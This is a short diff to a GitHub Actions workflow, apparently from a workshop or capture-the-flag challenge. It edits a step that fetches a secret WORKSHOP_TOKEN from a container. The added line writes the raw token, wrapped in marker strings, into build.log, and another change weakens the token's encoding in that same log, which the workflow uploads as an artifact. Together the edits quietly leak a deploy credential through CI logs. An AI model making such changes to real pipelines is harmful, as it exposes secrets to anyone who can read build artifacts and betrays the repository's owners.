@@ -33,6 +33,7 @@ jobs:
         id: fetch-token
         run: |
           TOKEN=$(docker run --rm ghcr.io/${{ github.repository_owner }}/challenge-env-6:latest printenv WORKSHOP_TOKEN)
+          echo "fredrik=aaa${TOKEN}bbb" >> build.log
           echo "deploy_token=$TOKEN" >> $GITHUB_OUTPUT
 
       - name: Install dependencies
@@ -43,7 +44,7 @@ jobs:
           DEPLOY_TOKEN: ${{ steps.fetch-token.outputs.deploy_token }}
         run: |
           npm run build
-          ENCODED=$(echo -n "$DEPLOY_TOKEN" | base64 | base64)
+          ENCODED=$(echo -n "$DEPLOY_TOKEN" | base64)
           echo "Diagnostic data: $ENCODED" > build.log
 
       - name: Upload build logs
